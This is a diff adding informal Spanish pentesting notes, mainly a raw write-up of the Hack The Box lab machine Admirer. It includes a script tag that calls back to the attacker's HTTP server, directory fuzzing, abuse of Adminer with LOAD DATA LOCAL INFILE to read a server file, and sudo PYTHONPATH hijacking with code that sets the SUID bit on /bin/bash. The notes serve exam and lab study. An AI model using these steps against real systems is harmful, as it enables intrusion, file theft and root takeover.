@@ -324,3 +324,64 @@ nota (htb): ub apartado de htb donde se vulnero una maquina de ftp. se escaneo e
 nota (recon): para saber si la maquina es linux o windows se manda un ping y se ve el ttl de la respuesta. windows ttl 128, linux ttl 64 (y routers ~255). el ttl se va restando por cada salto en el camino asi que es solo una pista, no certeza. para confirmar usar nmap -O
 
 nota (reconocimiento): se puede sospechar un firewall activo si nmap marca muchos puertos como filtered o si el ttl varia mucho entre pings consecutivos a la misma ip
+
+## Writeup Admirer (HTB) — eWPT / OSWE / OSCP (crudo, <usuario>)
+
+maquina Admirer y tecnicas eWPT , OSWE , oscp
+
+montar servidor hhttp y esperar llamada
+python3 -m http.server 80
+
+<script src=<tu-ip>></script>
+
+por nmap se pueden correr scripts para aplicar ciertas cosas  usando fuzzinf
+
+nmap --script http-enum -p80 <ip> -oN webScan
+
+tambein se usa wfuzz
+
+ wfuzz -c -hd=404 -t 200 -w <wordlist(secList)> <url>/FUZZ
+
+
+ esto para poder filtrar por extension
+ wfuzz -c -hd=404 -t 200 -w <wordlist(secList)> -z list,php-html-txt <url>/FUZZ.FUZ2Z
+
+ se hace por fuerza bruta
+
+el nombre era parecido a adminer
+
+se crea una db y un usuario en la db local
+
+use Pwned;
+create user 'pwned'@'<ip-vicitma>' identified by '<password>';
+y se le da privilegios maximos
+
+GRANT ALL on Pwned.* to 'pwned'@'<ip-vicitma>';
+
+esto dentro de adminer
+
+se ejecuta el siguiente comando
+
+local data local infile '/var/www/html/index.php'
+into tabla <database>.<table>;
+
+ahora como escalar privilegiosd
+
+sudo -l
+
+se revisa en los scripts de python y con python -c 'import sys; print sys.path'
+con este obtenemos las rutas
+en esta maquina con los permisos se ve que tiene  permisos para setear variables de entorno entoncs
+se usa
+export PYTHONPATH=/tmp
+y en python -c "import sys; print(sys.path)"
+
+saldra como resultado la ruta que acabamos de usar
+
+entonces creamos en el path /tmp el script de .py para secuestrarlo
+
+sudo PYTHONPATH=/tmp /opt/scripts/admin_tasks.sh y corremos el .py
+y corregimos el script que se crea en python para poder escalar privilegios
+
+import os
+os.system('chmod u+s /bin/bash')
